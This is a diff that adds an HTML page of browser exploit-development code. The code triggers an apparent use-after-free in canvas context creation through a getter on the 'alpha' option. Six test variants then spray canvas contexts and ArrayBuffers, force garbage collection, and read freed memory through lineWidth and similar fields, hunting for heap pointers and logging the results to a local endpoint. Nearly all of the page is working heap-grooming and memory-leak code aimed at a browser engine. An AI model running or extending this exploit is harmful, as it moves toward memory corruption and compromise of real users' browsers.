@@ -1,0 +1,659 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S25B</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<h2>S25B: Real Free — no canvas.width reset</h2>
+<p style="color:#f00">BUG IN ALL PREV TESTS: hitCanvas.width=0 resets state, NOT free!</p>
+<p style="color:#ff0">Fix: null refs only, use FinalizationRegistry to detect GC</p>
+<button id="b1" onclick="testA()" style="font-size:22px;padding:10px 30px;background:#f00;color:#fff;border:none;margin:5px">A: No-reset relay + AB(768)</button>
+<button id="b2" onclick="testB()" style="font-size:22px;padding:10px 30px;background:#f80;color:#fff;border:none;margin:5px">B: FinalizationRegistry + AB(768)</button>
+<button id="b3" onclick="testC()" style="font-size:22px;padding:10px 30px;background:#ff0;color:#000;border:none;margin:5px">C: Aggressive GC + multi-size AB</button>
+<button id="b4" onclick="testD()" style="font-size:22px;padding:10px 30px;background:#0f0;color:#000;border:none;margin:5px">D: setTimeout chain relay</button>
+<button id="b5" onclick="testE()" style="font-size:22px;padding:10px 30px;background:#0ff;color:#000;border:none;margin:5px">E: WeakRef + poll GC</button>
+<button id="b6" onclick="testF()" style="font-size:22px;padding:10px 30px;background:#f0f;color:#fff;border:none;margin:5px">F: Canvas removal relay</button>
+<div id="s" style="font-size:11px;margin-top:10px;white-space:pre;max-height:65vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+function hex32(v){return ("00000000"+(v>>>0).toString(16)).slice(-8);}
+function f64hex(v){
+  var buf=new ArrayBuffer(8);
+  new Float64Array(buf)[0]=v;
+  var u=new Uint32Array(buf);
+  return hex32(u[1])+hex32(u[0]);
+}
+
+function dumpFields(tag, dCtx){
+  var buf=new ArrayBuffer(8);
+  var f64=new Float64Array(buf);
+  var u32=new Uint32Array(buf);
+
+  var numFields=["lineWidth","miterLimit","globalAlpha","shadowOffsetX","shadowOffsetY","shadowBlur","lineDashOffset"];
+  for(var i=0;i<numFields.length;i++){
+    try{
+      var v=dCtx[numFields[i]];
+      f64[0]=v;
+      var hi=u32[1]>>>0, lo=u32[0]>>>0;
+      L(tag+": "+numFields[i]+"="+v+" hex="+hex32(hi)+hex32(lo));
+      if(v>=100000 && v<900000) L(tag+": *** AB MARKER! ***");
+      if((hi>=0x00000010 && hi<=0x000000FF) || (hi>=0x7f000000))
+        L(tag+": *** POSSIBLE HEAP PTR! ***");
+    }catch(e){L(tag+": "+numFields[i]+" ERR: "+e.message);}
+  }
+
+  try{
+    var fs=dCtx.fillStyle;
+    L(tag+": fillStyle='"+String(fs).substring(0,60)+"'");
+  }catch(e){L(tag+": fillStyle ERR: "+e.message);}
+  try{
+    var font=dCtx.font;
+    L(tag+": font='"+String(font).substring(0,60)+"'");
+  }catch(e){L(tag+": font ERR: "+e.message);}
+}
+
+function gcPressure(rounds, perRound){
+  for(var r=0;r<rounds;r++){
+    var junk=[];
+    for(var i=0;i<perRound;i++) junk.push(new ArrayBuffer(1024));
+    junk=null;
+  }
+}
+
+// === A: No-reset relay — just null, don't set width/height ===
+function testA(){
+  L("=== S25B-A: No-reset relay ===");
+
+  // UAF
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx){L("A: no dCtx");return;}
+
+  // Same-type spray
+  var sprayCtxs=[];
+  var sprayCanvases=[];
+  for(var i=0;i<20;i++){
+    var c=document.createElement("canvas");c.width=64;c.height=64;
+    var ctx=c.getContext("2d");ctx.lineWidth=8800+i;
+    sprayCtxs.push(ctx);sprayCanvases.push(c);
+  }
+
+  var lw=dCtx.lineWidth;
+  if(lw<8800||lw>=8820){L("A: spray miss lw="+lw);return;}
+  var hitIdx=lw-8800;
+  L("A: HIT idx="+hitIdx);
+
+  // Set marker
+  sprayCtxs[hitIdx].lineWidth=77777.77777;
+  if(dCtx.lineWidth!==77777.77777){L("A: marker fail");return;}
+  L("A: marker=77777.77777 OK");
+
+  // NULL refs only — NO width/height reset!
+  sprayCanvases[hitIdx]=null;
+  sprayCtxs[hitIdx]=null;
+  // All remaining spray refs keep other contexts alive (not our target)
+
+  // GC pressure
+  L("A: GC pressure...");
+  gcPressure(10, 3000);
+
+  // Check — if still 77777.77777, C++ object NOT freed
+  try{
+    var lw2=dCtx.lineWidth;
+    L("A: after GC lw="+lw2+" hex="+f64hex(lw2));
+    if(lw2===77777.77777){
+      L("A: marker INTACT — C++ obj NOT freed by GC");
+      L("A: (previous tests showed lw=1 because canvas.width=0 did STATE RESET, not free)");
+    }else if(lw2===1){
+      L("A: lw=1 default — freed + reinit?");
+    }else if(lw2===0){
+      L("A: lw=0 — ZEROED (freed!)");
+    }else{
+      L("A: *** lw CHANGED to "+lw2+" — something reclaimed! ***");
+    }
+  }catch(e){L("A: CRASH on read: "+e.message);return;}
+
+  // Now spray AB(768)
+  var abs=[];
+  for(var i=0;i<500;i++){
+    var ab=new ArrayBuffer(768);
+    var v=new Float64Array(ab);
+    v[0]=100000+i;
+    for(var j=1;j<v.length;j++) v[j]=100000+i+j*0.001;
+    abs.push(ab);
+  }
+  L("A: sprayed 500 x AB(768)");
+
+  // More GC
+  gcPressure(5, 3000);
+
+  try{
+    var lw3=dCtx.lineWidth;
+    L("A: after AB spray lw="+lw3+" hex="+f64hex(lw3));
+    if(lw3>=100000 && lw3<101000){
+      L("A: *** CROSS-TYPE HIT! AB reclaimed! ***");
+      dumpFields("A-HIT", dCtx);
+    }else{
+      dumpFields("A", dCtx);
+    }
+  }catch(e){L("A: CRASH after AB: "+e.message);}
+
+  abs=null;
+  L("=== S25B-A DONE ===");
+}
+
+// === B: FinalizationRegistry to detect actual GC ===
+function testB(){
+  L("=== S25B-B: FinalizationRegistry + AB(768) ===");
+
+  if(typeof FinalizationRegistry==="undefined"){
+    L("B: FinalizationRegistry NOT AVAILABLE!");return;
+  }
+
+  // UAF
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx){L("B: no dCtx");return;}
+
+  // Same-type spray
+  var sprayCtxs=[];
+  var sprayCanvases=[];
+  for(var i=0;i<20;i++){
+    var c=document.createElement("canvas");c.width=64;c.height=64;
+    var ctx=c.getContext("2d");ctx.lineWidth=8800+i;
+    sprayCtxs.push(ctx);sprayCanvases.push(c);
+  }
+
+  var lw=dCtx.lineWidth;
+  if(lw<8800||lw>=8820){L("B: spray miss lw="+lw);return;}
+  var hitIdx=lw-8800;
+  L("B: HIT idx="+hitIdx);
+
+  sprayCtxs[hitIdx].lineWidth=77777.77777;
+  if(dCtx.lineWidth!==77777.77777){L("B: marker fail");return;}
+
+  // Register FinalizationRegistry on the spray canvas AND context
+  var canvasFreed=false;
+  var ctxFreed=false;
+  var fr=new FinalizationRegistry(function(tag){
+    L("B: *** FinalizationRegistry: "+tag+" COLLECTED! ***");
+    if(tag==="canvas") canvasFreed=true;
+    if(tag==="ctx") ctxFreed=true;
+  });
+
+  fr.register(sprayCanvases[hitIdx], "canvas");
+  fr.register(sprayCtxs[hitIdx], "ctx");
+
+  // Null refs — NO width/height reset
+  sprayCanvases[hitIdx]=null;
+  sprayCtxs[hitIdx]=null;
+
+  // GC pressure in setTimeout loop — wait for FR callback
+  var attempts=0;
+  function tryGCAndCheck(){
+    attempts++;
+    L("B: GC attempt "+attempts+"...");
+
+    // GC pressure
+    gcPressure(5, 5000);
+
+    // Check FR callbacks
+    if(canvasFreed || ctxFreed){
+      L("B: FR fired! canvas="+canvasFreed+" ctx="+ctxFreed);
+      L("B: C++ object SHOULD be freed now!");
+
+      // Spray AB(768)
+      var abs=[];
+      for(var i=0;i<500;i++){
+        var ab=new ArrayBuffer(768);
+        var v=new Float64Array(ab);
+        v[0]=200000+i;
+        for(var j=1;j<v.length;j++) v[j]=200000+i+j*0.001;
+        abs.push(ab);
+      }
+      L("B: sprayed 500 x AB(768) after confirmed GC");
+
+      try{
+        dumpFields("B-POST-GC", dCtx);
+      }catch(e){L("B: CRASH after spray: "+e.message);}
+
+      abs=null;
+      L("=== S25B-B DONE ===");
+      return;
+    }
+
+    // Check lineWidth too
+    try{
+      var lw2=dCtx.lineWidth;
+      L("B: lw="+lw2+" (marker=77777.77777)");
+      if(lw2!==77777.77777){
+        L("B: *** lw changed without FR! ***");
+        // Spray anyway
+        var abs=[];
+        for(var i=0;i<500;i++){
+          var ab=new ArrayBuffer(768);
+          var v=new Float64Array(ab);
+          v[0]=200000+i;
+          for(var j=1;j<v.length;j++) v[j]=200000+i+j*0.001;
+          abs.push(ab);
+        }
+        L("B: sprayed 500 x AB(768)");
+        dumpFields("B-CHANGED", dCtx);
+        abs=null;
+        L("=== S25B-B DONE ===");
+        return;
+      }
+    }catch(e){
+      L("B: CRASH on check: "+e.message);
+      L("=== S25B-B DONE ===");
+      return;
+    }
+
+    if(attempts<20){
+      setTimeout(tryGCAndCheck, 50);
+    }else{
+      L("B: 20 attempts, FR never fired. C++ obj still alive.");
+      L("B: Final lw="+dCtx.lineWidth);
+      L("=== S25B-B DONE ===");
+    }
+  }
+
+  setTimeout(tryGCAndCheck, 50);
+}
+
+// === C: Aggressive GC with WeakRef monitoring ===
+function testC(){
+  L("=== S25B-C: Aggressive GC + multi-size ===");
+
+  if(typeof WeakRef==="undefined"){L("C: no WeakRef");return;}
+
+  // UAF
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx){L("C: no dCtx");return;}
+
+  // Same-type spray
+  var sprayCtxs=[];
+  var sprayCanvases=[];
+  for(var i=0;i<20;i++){
+    var c=document.createElement("canvas");c.width=64;c.height=64;
+    var ctx=c.getContext("2d");ctx.lineWidth=8800+i;
+    sprayCtxs.push(ctx);sprayCanvases.push(c);
+  }
+
+  var lw=dCtx.lineWidth;
+  if(lw<8800||lw>=8820){L("C: spray miss lw="+lw);return;}
+  var hitIdx=lw-8800;
+  L("C: HIT idx="+hitIdx);
+
+  sprayCtxs[hitIdx].lineWidth=77777.77777;
+  if(dCtx.lineWidth!==77777.77777){L("C: marker fail");return;}
+
+  // WeakRef to detect collection
+  var weakCanvas=new WeakRef(sprayCanvases[hitIdx]);
+  var weakCtx=new WeakRef(sprayCtxs[hitIdx]);
+
+  // Null refs
+  sprayCanvases[hitIdx]=null;
+  sprayCtxs[hitIdx]=null;
+
+  // Also null ALL other spray refs to reduce memory pressure obstacles
+  for(var i=0;i<sprayCtxs.length;i++){
+    sprayCtxs[i]=null;
+    sprayCanvases[i]=null;
+  }
+  sprayCtxs=null;
+  sprayCanvases=null;
+
+  var attempts=0;
+  function tryGC(){
+    attempts++;
+
+    // Check WeakRef
+    var canvasAlive=weakCanvas.deref()!==undefined;
+    var ctxAlive=weakCtx.deref()!==undefined;
+    L("C: attempt "+attempts+" canvas="+(canvasAlive?"alive":"DEAD")+" ctx="+(ctxAlive?"alive":"DEAD"));
+
+    if(!canvasAlive || !ctxAlive){
+      L("C: *** JS wrapper GC'd! ***");
+
+      // AB spray
+      var abs=[];
+      var sizes=[512,640,768,896,1024,1280,1536];
+      for(var si=0;si<sizes.length;si++){
+        var sz=sizes[si];
+        for(var i=0;i<80;i++){
+          var ab=new ArrayBuffer(sz);
+          var v=new Float64Array(ab);
+          v[0]=sz*1000+i;
+          for(var j=1;j<v.length;j++) v[j]=sz*1000+i+j*0.001;
+          abs.push(ab);
+        }
+      }
+      L("C: sprayed "+abs.length+" ABs across 7 sizes");
+
+      try{
+        dumpFields("C-FREED", dCtx);
+      }catch(e){L("C: CRASH: "+e.message);}
+
+      abs=null;
+      L("=== S25B-C DONE ===");
+      return;
+    }
+
+    // GC pressure — diverse allocation patterns
+    var junk1=[];
+    for(var i=0;i<10000;i++) junk1.push({x:new Array(10), y:i});
+    junk1=null;
+    var junk2=[];
+    for(var i=0;i<5000;i++) junk2.push(new ArrayBuffer(512));
+    junk2=null;
+    var junk3=[];
+    for(var i=0;i<3000;i++) junk3.push("str_"+i+"_".padEnd(100,"x"));
+    junk3=null;
+
+    try{
+      var lw2=dCtx.lineWidth;
+      if(lw2!==77777.77777){
+        L("C: *** lw changed to "+lw2+" hex="+f64hex(lw2)+" ***");
+      }
+    }catch(e){L("C: read ERR: "+e.message);}
+
+    if(attempts<30){
+      setTimeout(tryGC, 30);
+    }else{
+      L("C: 30 attempts, never freed");
+      L("=== S25B-C DONE ===");
+    }
+  }
+
+  setTimeout(tryGC, 30);
+}
+
+// === D: setTimeout chain — spray between GC rounds ===
+function testD(){
+  L("=== S25B-D: setTimeout chain relay ===");
+
+  // UAF
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx){L("D: no dCtx");return;}
+
+  // Same-type spray
+  var sprayCtxs=[];
+  var sprayCanvases=[];
+  for(var i=0;i<20;i++){
+    var c=document.createElement("canvas");c.width=64;c.height=64;
+    var ctx=c.getContext("2d");ctx.lineWidth=8800+i;
+    sprayCtxs.push(ctx);sprayCanvases.push(c);
+  }
+
+  var lw=dCtx.lineWidth;
+  if(lw<8800||lw>=8820){L("D: spray miss lw="+lw);return;}
+  var hitIdx=lw-8800;
+  L("D: HIT idx="+hitIdx);
+
+  sprayCtxs[hitIdx].lineWidth=77777.77777;
+  if(dCtx.lineWidth!==77777.77777){L("D: marker fail");return;}
+
+  // NULL without reset, also null ALL other spray refs
+  for(var i=0;i<20;i++){
+    sprayCtxs[i]=null;
+    sprayCanvases[i]=null;
+  }
+  sprayCtxs=null;
+  sprayCanvases=null;
+  canvas=null; // null UAF canvas too!
+
+  // Chain of setTimeout — each creates GC pressure + AB spray + read
+  var round=0;
+  var abs=[]; // Keep ABs alive across rounds
+
+  function doRound(){
+    round++;
+
+    // GC pressure
+    var junk=[];
+    for(var i=0;i<10000;i++) junk.push(new ArrayBuffer(256));
+    junk=null;
+
+    // Spray more ABs
+    for(var i=0;i<100;i++){
+      var ab=new ArrayBuffer(768);
+      var v=new Float64Array(ab);
+      v[0]=round*100000+i;
+      for(var j=1;j<v.length;j++) v[j]=round*100000+i+j*0.001;
+      abs.push(ab);
+    }
+
+    try{
+      var lw2=dCtx.lineWidth;
+      L("D: round "+round+" lw="+lw2+" hex="+f64hex(lw2)+" total_abs="+abs.length);
+      if(lw2!==77777.77777 && lw2!==1){
+        L("D: *** VALUE CHANGED! ***");
+        if(lw2>=100000) L("D: *** AB MARKER HIT! ***");
+        dumpFields("D-R"+round, dCtx);
+        L("=== S25B-D DONE ===");
+        return;
+      }
+    }catch(e){
+      L("D: CRASH round "+round+": "+e.message);
+      L("=== S25B-D DONE ===");
+      return;
+    }
+
+    if(round<30){
+      setTimeout(doRound, 50);
+    }else{
+      L("D: 30 rounds done, lw="+dCtx.lineWidth);
+      abs=null;
+      L("=== S25B-D DONE ===");
+    }
+  }
+
+  setTimeout(doRound, 100);
+}
+
+// === E: WeakRef poll — precise GC detection ===
+function testE(){
+  L("=== S25B-E: WeakRef poll ===");
+
+  if(typeof WeakRef==="undefined"){L("E: no WeakRef");return;}
+
+  // Create canary object + WeakRef — when canary is GC'd, we know GC ran
+  var canary={tag:"canary"};
+  var weakCanary=new WeakRef(canary);
+
+  // UAF + spray setup (same as before but keeping it short)
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx){L("E: no dCtx");return;}
+
+  var sprayCtxs=[];var sprayCanvases=[];
+  for(var i=0;i<20;i++){
+    var c=document.createElement("canvas");c.width=64;c.height=64;
+    var ctx=c.getContext("2d");ctx.lineWidth=8800+i;
+    sprayCtxs.push(ctx);sprayCanvases.push(c);
+  }
+
+  var lw=dCtx.lineWidth;
+  if(lw<8800||lw>=8820){L("E: miss lw="+lw);return;}
+  var hitIdx=lw-8800;
+  L("E: HIT idx="+hitIdx);
+
+  sprayCtxs[hitIdx].lineWidth=77777.77777;
+  if(dCtx.lineWidth!==77777.77777){L("E: marker fail");return;}
+
+  // WeakRef on spray objects
+  var weakSprayCanvas=new WeakRef(sprayCanvases[hitIdx]);
+  var weakSprayCtx=new WeakRef(sprayCtxs[hitIdx]);
+
+  // Null EVERYTHING
+  for(var i=0;i<20;i++){sprayCtxs[i]=null;sprayCanvases[i]=null;}
+  sprayCtxs=null;sprayCanvases=null;canvas=null;
+  canary=null; // null canary too
+
+  var attempts=0;
+  function poll(){
+    attempts++;
+
+    // Allocate + free for GC pressure
+    var tmp=[];
+    for(var i=0;i<20000;i++) tmp.push(new ArrayBuffer(128));
+    tmp=null;
+
+    var canaryAlive=weakCanary.deref()!==undefined;
+    var sprayCanvasAlive=weakSprayCanvas.deref()!==undefined;
+    var sprayCtxAlive=weakSprayCtx.deref()!==undefined;
+
+    L("E: #"+attempts+" canary="+(canaryAlive?"Y":"N")+" canvas="+(sprayCanvasAlive?"Y":"N")+" ctx="+(sprayCtxAlive?"Y":"N"));
+
+    if(!canaryAlive) L("E: GC confirmed running (canary dead)");
+    if(!sprayCanvasAlive) L("E: spray canvas GC'd!");
+    if(!sprayCtxAlive) L("E: spray ctx GC'd!");
+
+    try{
+      var lw2=dCtx.lineWidth;
+      L("E: lw="+lw2);
+    }catch(e){L("E: lw CRASH: "+e.message);}
+
+    if((!sprayCanvasAlive && !sprayCtxAlive) || attempts>=40){
+      if(!sprayCanvasAlive){
+        // Freed! Now spray
+        var abs=[];
+        for(var i=0;i<500;i++){
+          var ab=new ArrayBuffer(768);
+          var v=new Float64Array(ab);
+          v[0]=300000+i;
+          for(var j=1;j<v.length;j++) v[j]=300000+i+j*0.001;
+          abs.push(ab);
+        }
+        L("E: sprayed 500 x AB(768)");
+        try{dumpFields("E-FINAL", dCtx);}catch(e){L("E: final CRASH: "+e.message);}
+        abs=null;
+      }
+      L("=== S25B-E DONE ===");
+      return;
+    }
+
+    setTimeout(poll, 50);
+  }
+
+  setTimeout(poll, 100);
+}
+
+// === F: Canvas removal — detach from document ===
+function testF(){
+  L("=== S25B-F: Canvas in DOM + removal relay ===");
+
+  // This time, ADD spray canvases to DOM, then removeChild
+  // DOM removal might trigger faster C++ destruction
+
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx){L("F: no dCtx");return;}
+
+  // Same-type spray — add to DOM
+  var sprayCtxs=[];
+  var sprayCanvases=[];
+  var container=document.createElement("div");
+  container.style.cssText="position:absolute;left:-9999px;top:-9999px";
+  document.body.appendChild(container);
+
+  for(var i=0;i<20;i++){
+    var c=document.createElement("canvas");c.width=64;c.height=64;
+    container.appendChild(c);
+    var ctx=c.getContext("2d");ctx.lineWidth=8800+i;
+    sprayCtxs.push(ctx);sprayCanvases.push(c);
+  }
+
+  var lw=dCtx.lineWidth;
+  if(lw<8800||lw>=8820){L("F: miss lw="+lw);return;}
+  var hitIdx=lw-8800;
+  L("F: HIT idx="+hitIdx);
+
+  sprayCtxs[hitIdx].lineWidth=77777.77777;
+  if(dCtx.lineWidth!==77777.77777){L("F: marker fail");return;}
+
+  // Remove hit canvas from DOM + null JS refs
+  container.removeChild(sprayCanvases[hitIdx]);
+  sprayCanvases[hitIdx]=null;
+  sprayCtxs[hitIdx]=null;
+
+  // Also remove ALL other spray canvases from DOM
+  while(container.firstChild) container.removeChild(container.firstChild);
+  for(var i=0;i<20;i++){sprayCtxs[i]=null;sprayCanvases[i]=null;}
+  document.body.removeChild(container);
+  container=null;
+  sprayCtxs=null;sprayCanvases=null;
+
+  // GC + AB spray in setTimeout chain
+  var round=0;
+  var abs=[];
+  function doRound(){
+    round++;
+    gcPressure(3, 5000);
+
+    for(var i=0;i<100;i++){
+      var ab=new ArrayBuffer(768);
+      var v=new Float64Array(ab);
+      v[0]=400000+round*1000+i;
+      for(var j=1;j<v.length;j++) v[j]=400000+round*1000+i+j*0.001;
+      abs.push(ab);
+    }
+
+    try{
+      var lw2=dCtx.lineWidth;
+      L("F: round "+round+" lw="+lw2+" hex="+f64hex(lw2));
+      if(lw2!==77777.77777 && lw2!==1){
+        L("F: *** VALUE CHANGED! ***");
+        dumpFields("F-R"+round, dCtx);
+        L("=== S25B-F DONE ===");
+        return;
+      }
+    }catch(e){
+      L("F: CRASH round "+round+": "+e.message);
+      L("=== S25B-F DONE ===");
+      return;
+    }
+
+    if(round<20){
+      setTimeout(doRound, 100);
+    }else{
+      L("F: 20 rounds, lw="+dCtx.lineWidth);
+      abs=null;
+      L("=== S25B-F DONE ===");
+    }
+  }
+
+  setTimeout(doRound, 100);
+}
+</script>
+</body>
+</html>
